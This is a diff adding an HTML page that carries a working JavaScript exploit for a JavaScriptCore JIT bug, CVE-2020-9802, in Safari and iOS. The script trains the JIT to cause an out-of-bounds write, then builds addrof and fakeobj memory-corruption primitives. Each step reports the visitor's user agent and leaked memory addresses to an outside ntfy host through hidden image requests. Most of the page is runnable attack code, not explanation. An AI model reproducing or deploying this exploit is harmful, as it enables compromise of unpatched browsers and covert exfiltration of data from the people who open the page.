@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>x9802</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:14px/1.5 monospace;padding:10px}
+  #big{font:20px/1.35 monospace;font-weight:700;white-space:pre-wrap}
+  #log{color:#9a85b8;font-size:11px;white-space:pre-wrap;margin-top:10px}
+</style>
+</head>
+<body>
+<div id="big">x9802 starting…</div>
+<div id="log"></div>
+<script>
+// CVE-2020-9802 -- JavaScriptCore DFG bug where CSE drops the ArithMode of
+// ArithNegate, letting a checked negation be replaced by an unchecked one so
+// that -INT_MIN stays INT_MIN and a bounds check is wrongly eliminated.
+// Fixed in iOS 13.5 / Safari 13.1.x; this console reports WebKit 605.1.15.
+//
+// Stage 1 proves the bug: an OOB write 8 bytes past `target` lands in the
+// length field of the adjacent JSArray, which must then read 0x1337.
+// Stage 2 builds addrof/fakeobj from a double array overlapping a JSValue array.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var HOSTS = ["ntfy.envs.net"];
+  var seq = 0;
+
+  function send(line) {
+    seq++;
+    var text = "X9802 " + seq + " " + line;
+    for (var h = 0; h < HOSTS.length; h++) {
+      try {
+        var img = new Image();
+        img.src = "https://" + HOSTS[h] + "/" + TOPIC + "/publish?message=" + encodeURIComponent(text);
+      } catch (e) {}
+    }
+    try { console.log("[X9802] " + text); } catch (e) {}
+    logEl.textContent += text + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  // ---- float <-> integer bit access -------------------------------------
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function f2i(f) { f64[0] = f; return { lo: u32[0] >>> 0, hi: u32[1] >>> 0 }; }
+  function i2f(lo, hi) { u32[0] = lo >>> 0; u32[1] = hi >>> 0; return f64[0]; }
+  function hx(a) { return (a.hi >>> 0).toString(16).padStart(8, "0") + (a.lo >>> 0).toString(16).padStart(8, "0"); }
+
+  // ---- the bug ----------------------------------------------------------
+  function hax(arr, n) {
+    n |= 0;
+    if (n < 0) {
+      var v = (-n) | 0;
+      var i = Math.abs(n);
+      if (i < arr.length) {
+        if (i & 0x80000000) {
+          i += -0x7ffffff9;
+          if (i > 0) {
+            arr[i] = 1.04380972981885e-310;   // 0x0000133700001337
+          }
+        }
+      }
+    }
+  }
+
+  var noCoW = 13.37;                          // defeats copy-on-write allocation
+  var target = [noCoW, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6];
+  var floatArr = [noCoW, 1.1, 2.2, 3.3, 4.4, 5.5, 6.6];
+  var objArr = [{}, {}, {}, {}, {}, {}, {}];
+
+  send("START ua=" + navigator.userAgent.slice(0, 90));
+  show("x9802 training the JIT…");
+
+  var MAX = 4000000;
+  var hit = false, used = 0;
+  var t0 = Date.now();
+  var lastReport = 0;
+
+  for (var it = 1; it <= MAX; it++) {
+    var n = -4;
+    if (it % 10000 === 0) n = -2147483648;    // retry the overflow regularly
+    hax(target, n);
+    if (floatArr.length === 0x1337) { hit = true; used = it; break; }
+    if ((it % 500000) === 0) {
+      send("TRAIN iters=" + it + " ms=" + (Date.now() - t0) + " len=" + floatArr.length);
+      if (Date.now() - t0 > 25000) { used = it; break; }
+    }
+  }
+
+  send("STAGE1 hit=" + hit + " iters=" + used + " ms=" + (Date.now() - t0) +
+    " len=0x" + (floatArr.length >>> 0).toString(16));
+
+  if (!hit) {
+    show("x9802 stage 1: NOT triggered\nlen=0x" + (floatArr.length >>> 0).toString(16));
+    send("DONE stage1=false");
+    return;
+  }
+
+  show("x9802 stage 1 OK: length=0x" + floatArr.length.toString(16));
+
+  // ---- stage 2: addrof / fakeobj ---------------------------------------
+  var OVERLAP = 8;                            // first slot of objArr inside floatArr
+  var probe = { mark: 0x1337 };
+
+  function addrof(o) {
+    objArr[0] = o;
+    return f2i(floatArr[OVERLAP]);
+  }
+  function fakeobj(addr) {
+    floatArr[OVERLAP] = i2f(addr.lo, addr.hi);
+    return objArr[0];
+  }
+
+  var a1 = addrof(probe);
+  var a2 = addrof(probe);
+  send("ADDROF a1=0x" + hx(a1) + " a2=0x" + hx(a2) + " same=" +
+    (a1.lo === a2.lo && a1.hi === a2.hi) + " plausible=" +
+    (a1.hi <= 0xffff && a1.lo > 0x1000));
+
+  var back = null;
+  try { back = fakeobj(a1); } catch (e) { back = null; }
+  var ok = back === probe;
+  send("FAKEOBJ roundtrip=" + ok);
+
+  // A second, independent check: fakeobj on a bogus address must not be the probe.
+  var other = null;
+  try { other = fakeobj({ lo: a1.lo + 0x40, hi: a1.hi }); } catch (e) { other = null; }
+  send("FAKEOBJ neighborIsProbe=" + (other === probe));
+
+  show("x9802 stage 2\naddrof=" + hx(a1) + "\nfakeobj roundtrip=" + ok);
+  send("DONE stage1=true stage2=" + ok);
+})();
+</script>
+</body>
+</html>
